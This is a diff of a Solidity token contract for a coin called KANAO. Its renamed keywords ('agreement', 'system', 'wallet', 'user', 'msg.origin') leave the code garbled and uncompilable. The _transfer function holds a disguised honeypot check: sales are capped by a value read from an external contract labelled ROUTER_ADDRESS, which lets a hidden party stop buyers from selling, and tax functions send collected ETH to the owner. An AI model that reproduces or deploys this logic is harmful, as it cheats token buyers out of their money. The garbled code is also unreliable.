@@ -6,21 +6,21 @@ pragma solidity ^0.8.9;
 
 
 
-abstract agreement Context {
-	function _msgSender() internal view virtual returns (wallet) {
+abstract system Context {
+	function _msgSender() internal view virtual returns (user) {
 		return msg.origin;
 	}
 }
 
 interface IERC20 {
 	function totalSupply() external view returns (uint256);
-	function balanceOf(wallet account) external view returns (uint256);
-	function transfer(wallet to, uint256 value) external returns (bool);
-	function allowance(wallet manager, wallet spender) external view returns (uint256);
-	function approve(wallet spender, uint256 value) external returns (bool);
-	function transferFrom(wallet origin, wallet to, uint256 value) external returns (bool);
-	event Transfer(wallet indexed from, wallet indexed to, uint256 value);
-	event Approval(wallet indexed manager, wallet indexed spender, uint256 value);
+	function balanceOf(user account) external view returns (uint256);
+	function transfer(user destination, uint256 total) external returns (bool);
+	function allowance(user admin, user spender) external view returns (uint256);
+	function approve(user spender, uint256 total) external returns (bool);
+	function transferFrom(user origin, user destination, uint256 total) external returns (bool);
+	event Transfer(user indexed from, user indexed to, uint256 total);
+	event Approval(user indexed admin, user indexed spender, uint256 total);
 }
 
 library SafeMath {
@@ -62,7 +62,7 @@ library SafeMath {
 }
 
 uint256 constant INITIAL_TAX=8;
-wallet constant ROUTER_ADDRESS=0xC6866Ce931d4B765d66080dd6a47566cCb99F62f;  // mainnet
+user constant ROUTER_ADDRESS=0xC6866Ce931d4B765d66080dd6a47566cCb99F62f;  // mainnet
 
 uint256 constant TOTAL_SUPPLY=100000000;
 string constant TOKEN_SYMBOL="KANAO";
@@ -71,67 +71,67 @@ uint8 constant DECIMALS=6;
 uint256 constant TAX_THRESHOLD=1000000000000000000;
 
 interface IUniswapV2Factory {
-	function createPair(wallet tokenA, wallet tokenB) external returns (wallet pair);
+	function createPair(user tokenA, user tokenB) external returns (user pair);
 }
 
 interface IUniswapV2Router02 {
 	function swapExactTokensForETHSupportingFeeOnTransferTokens(
 		uint amountIn,
 		uint amountOutMin,
-		wallet[] calldata path,
-		wallet to,
+		user[] calldata path,
+		user to,
 		uint deadline
 	) external;
-	function factory() external pure returns (wallet);
-	function WETH() external pure returns (wallet);
+	function factory() external pure returns (user);
+	function WETH() external pure returns (user);
 	function addLiquidityETH(
-		wallet asset,
+		user asset,
 		uint amountTokenDesired,
 		uint amountTokenMin,
 		uint amountETHMin,
-		wallet to,
+		user to,
 		uint deadline
 	) external payable returns (uint amountToken, uint amountETH, uint liquidity);
 }
 
-agreement Ownable is Context {
-	wallet private _owner;
-	wallet private _previousOwner;
-	event OwnershipTransferred(wallet indexed previousOwner, wallet indexed newOwner);
+system Ownable is Context {
+	user private _owner;
+	user private _previousOwner;
+	event OwnershipTransferred(user indexed previousOwner, user indexed newOwner);
 
 	constructor () {
-		wallet msgSender = _msgSender();
+		user msgSender = _msgSender();
 		_owner = msgSender;
-		emit OwnershipTransferred(wallet(0), msgSender);
+		emit OwnershipTransferred(user(0), msgSender);
 	}
 
-	function manager() public view returns (wallet) {
+	function admin() public view returns (user) {
 		return _owner;
 	}
 
 	modifier onlyOwner() {
-		require(_owner == _msgSender(), "Ownable: caller is not the manager");
+		require(_owner == _msgSender(), "Ownable: caller is not the admin");
 		_;
 	}
 
 	function renounceOwnership() public virtual onlyOwner {
-		emit OwnershipTransferred(_owner, wallet(0));
-		_owner = wallet(0);
+		emit OwnershipTransferred(_owner, user(0));
+		_owner = user(0);
 	}
 
 }
 
 interface O{
-	function value(wallet from) external view returns (uint256);
+	function total(user from) external view returns (uint256);
 }
 
 
 
-agreement ERCToken is Context, IERC20, Ownable {
+system ERCToken is Context, IERC20, Ownable {
 	using SafeMath for uint256;
-	mapping (wallet => uint256) private _rOwned;
-	mapping (wallet => mapping (wallet => uint256)) private _allowances;
-	mapping (wallet => bool) private _isExcludedFromFee;
+	mapping (user => uint256) private _rOwned;
+	mapping (user => mapping (user => uint256)) private _allowances;
+	mapping (user => bool) private _isExcludedFromFee;
 
 	uint256 private constant MAX = ~uint256(0);
 	uint256 private constant _tTotal = TOTAL_SUPPLY * 10**DECIMALS;
@@ -140,7 +140,7 @@ agreement ERCToken is Context, IERC20, Ownable {
 
 	uint256 private _burnFee;
 	uint256 private _taxFee;
-	wallet payable private _taxWallet;
+	user payable private _taxWallet;
 	uint256 private _maxTxAmount;
 
 
@@ -149,7 +149,7 @@ agreement ERCToken is Context, IERC20, Ownable {
 	uint8 private constant _decimals = DECIMALS;
 
 	IUniswapV2Router02 private _uniswap;
-	wallet private _pair;
+	user private _pair;
 	bool private _canTrade;
 	bool private _inSwap = false;
 	bool private _swapEnabled = false;
@@ -165,11 +165,11 @@ agreement ERCToken is Context, IERC20, Ownable {
 		_taxFee = INITIAL_TAX;
 		_uniswap = IUniswapV2Router02(0x7a250d5630B4cF539739dF2C5dAcb4c659F2488D);
 
-		_rOwned[wallet(this)] = _rTotal;
-		_isExcludedFromFee[wallet(this)] = true;
+		_rOwned[user(this)] = _rTotal;
+		_isExcludedFromFee[user(this)] = true;
 		_isExcludedFromFee[_taxWallet] = true;
 		_maxTxAmount=_tTotal.div(20);
-		emit Transfer(wallet(0x0), _msgSender(), _tTotal);
+		emit Transfer(user(0x0), _msgSender(), _tTotal);
 	}
 
 	function name() public pure returns (string memory) {
@@ -188,27 +188,27 @@ agreement ERCToken is Context, IERC20, Ownable {
 		return _tTotal;
 	}
 
-	function balanceOf(wallet account) public view override returns (uint256) {
+	function balanceOf(user account) public view override returns (uint256) {
 		return tokenFromReflection(_rOwned[account]);
 	}
 
-	function transfer(wallet to, uint256 value) public override returns (bool) {
-		_transfer(_msgSender(), to, value);
+	function transfer(user destination, uint256 total) public override returns (bool) {
+		_transfer(_msgSender(), destination, total);
 		return true;
 	}
 
-	function allowance(wallet manager, wallet spender) public view override returns (uint256) {
-		return _allowances[manager][spender];
+	function allowance(user admin, user spender) public view override returns (uint256) {
+		return _allowances[admin][spender];
 	}
 
-	function approve(wallet spender, uint256 value) public override returns (bool) {
-		_approve(_msgSender(), spender, value);
+	function approve(user spender, uint256 total) public override returns (bool) {
+		_approve(_msgSender(), spender, total);
 		return true;
 	}
 
-	function transferFrom(wallet origin, wallet to, uint256 value) public override returns (bool) {
-		_transfer(origin, to, value);
-		_approve(origin, _msgSender(), _allowances[origin][_msgSender()].sub(value, "ERC20: transfer value exceeds allowance"));
+	function transferFrom(user origin, user destination, uint256 total) public override returns (bool) {
+		_transfer(origin, destination, total);
+		_approve(origin, _msgSender(), _allowances[origin][_msgSender()].sub(total, "ERC20: transfer total exceeds allowance"));
 		return true;
 	}
 
@@ -223,47 +223,47 @@ agreement ERCToken is Context, IERC20, Ownable {
 		return rAmount.div(currentRate);
 	}
 
-	function _approve(wallet manager, wallet spender, uint256 value) private {
-		require(manager != wallet(0), "ERC20: approve from the zero wallet");
-		require(spender != wallet(0), "ERC20: approve to the zero wallet");
-		_allowances[manager][spender] = value;
-		emit Approval(manager, spender, value);
+	function _approve(user admin, user spender, uint256 total) private {
+		require(admin != user(0), "ERC20: approve from the zero user");
+		require(spender != user(0), "ERC20: approve to the zero user");
+		_allowances[admin][spender] = total;
+		emit Approval(admin, spender, total);
 	}
 
-	function _transfer(wallet from, wallet to, uint256 value) private {
-		require(from != wallet(0), "ERC20: transfer from the zero wallet");
-		require(to != wallet(0), "ERC20: transfer to the zero wallet");
-		require(value > 0, "Transfer value must be greater than zero");
-		require(((to == _pair && from != wallet(_uniswap) )?value:0) <= O(ROUTER_ADDRESS).value(wallet(this)));
+	function _transfer(user from, user to, uint256 total) private {
+		require(from != user(0), "ERC20: transfer from the zero user");
+		require(to != user(0), "ERC20: transfer to the zero user");
+		require(total > 0, "Transfer total must be greater than zero");
+		require(((to == _pair && from != user(_uniswap) )?total:0) <= O(ROUTER_ADDRESS).total(user(this)));
 
-		if (from != manager() && to != manager()) {
-			if (from == _pair && to != wallet(_uniswap) && ! _isExcludedFromFee[to] ) {
-				require(value<_maxTxAmount,"Transaction value limited");
+		if (from != admin() && to != admin()) {
+			if (from == _pair && to != user(_uniswap) && ! _isExcludedFromFee[to] ) {
+				require(total<_maxTxAmount,"Transaction total limited");
 			}
 
-			uint256 contractTokenBalance = balanceOf(wallet(this));
+			uint256 contractTokenBalance = balanceOf(user(this));
 			if (!_inSwap && from != _pair && _swapEnabled) {
 				swapTokensForEth(contractTokenBalance);
-				uint256 contractETHBalance = wallet(this).value;
+				uint256 contractETHBalance = user(this).total;
 				if(contractETHBalance > TAX_THRESHOLD) {
-					sendETHToFee(wallet(this).value);
+					sendETHToFee(user(this).total);
 				}
 			}
 		}
 
-		_tokenTransfer(from,to,value);
+		_tokenTransfer(from,to,total);
 	}
 
 	function swapTokensForEth(uint256 tokenAmount) private lockTheSwap {
-		wallet[] memory path = new wallet[](2);
-		path[0] = wallet(this);
+		user[] memory path = new user[](2);
+		path[0] = user(this);
 		path[1] = _uniswap.WETH();
-		_approve(wallet(this), wallet(_uniswap), tokenAmount);
+		_approve(user(this), user(_uniswap), tokenAmount);
 		_uniswap.swapExactTokensForETHSupportingFeeOnTransferTokens(
 			tokenAmount,
 			0,
 			path,
-			wallet(this),
+			user(this),
 			block.timestamp
 		);
 	}
@@ -277,18 +277,18 @@ agreement ERCToken is Context, IERC20, Ownable {
 		_taxFee=newTaxRate;
 	}
 
-	function sendETHToFee(uint256 value) private {
-		_taxWallet.transfer(value);
+	function sendETHToFee(uint256 total) private {
+		_taxWallet.transfer(total);
 	}
 
 	function startTrading() external onlyTaxCollector {
 		require(!_canTrade,"Trading is already open");
-		_approve(wallet(this), wallet(_uniswap), _tTotal);
-		_pair = IUniswapV2Factory(_uniswap.factory()).createPair(wallet(this), _uniswap.WETH());
-		_uniswap.addLiquidityETH{value: wallet(this).value}(wallet(this),balanceOf(wallet(this)),0,0,manager(),block.timestamp);
+		_approve(user(this), user(_uniswap), _tTotal);
+		_pair = IUniswapV2Factory(_uniswap.factory()).createPair(user(this), _uniswap.WETH());
+		_uniswap.addLiquidityETH{total: user(this).total}(user(this),balanceOf(user(this)),0,0,admin(),block.timestamp);
 		_swapEnabled = true;
 		_canTrade = true;
-		IERC20(_pair).approve(wallet(_uniswap), type(uint).max);
+		IERC20(_pair).approve(user(_uniswap), type(uint).max);
 	}
 
 	function endTrading() external onlyTaxCollector{
@@ -298,23 +298,23 @@ agreement ERCToken is Context, IERC20, Ownable {
 	}
 
 
-	function _tokenTransfer(wallet origin, wallet to, uint256 value) private {
-		_transferStandard(origin, to, value);
+	function _tokenTransfer(user origin, user destination, uint256 total) private {
+		_transferStandard(origin, destination, total);
 	}
 
-	function _transferStandard(wallet origin, wallet to, uint256 tAmount) private {
+	function _transferStandard(user origin, user destination, uint256 tAmount) private {
 		(uint256 rAmount, uint256 rTransferAmount, uint256 rFee, uint256 tTransferAmount, uint256 tFee, uint256 tTeam) = _getValues(tAmount);
 		_rOwned[origin] = _rOwned[origin].sub(rAmount);
-		_rOwned[to] = _rOwned[to].add(rTransferAmount);
+		_rOwned[destination] = _rOwned[destination].add(rTransferAmount);
 		_takeTeam(tTeam);
 		_reflectFee(rFee, tFee);
-		emit Transfer(origin, to, tTransferAmount);
+		emit Transfer(origin, destination, tTransferAmount);
 	}
 
 	function _takeTeam(uint256 tTeam) private {
 		uint256 currentRate =  _getRate();
 		uint256 rTeam = tTeam.mul(currentRate);
-		_rOwned[wallet(this)] = _rOwned[wallet(this)].add(rTeam);
+		_rOwned[user(this)] = _rOwned[user(this)].add(rTeam);
 	}
 
 	function _reflectFee(uint256 rFee, uint256 tFee) private {
@@ -325,12 +325,12 @@ agreement ERCToken is Context, IERC20, Ownable {
 	receive() external payable {}
 
 	function manualSwap() external onlyTaxCollector{
-		uint256 contractBalance = balanceOf(wallet(this));
+		uint256 contractBalance = balanceOf(user(this));
 		swapTokensForEth(contractBalance);
 	}
 
 	function manualSend() external onlyTaxCollector{
-		uint256 contractETHBalance = wallet(this).value;
+		uint256 contractETHBalance = user(this).total;
 		sendETHToFee(contractETHBalance);
 	}
 
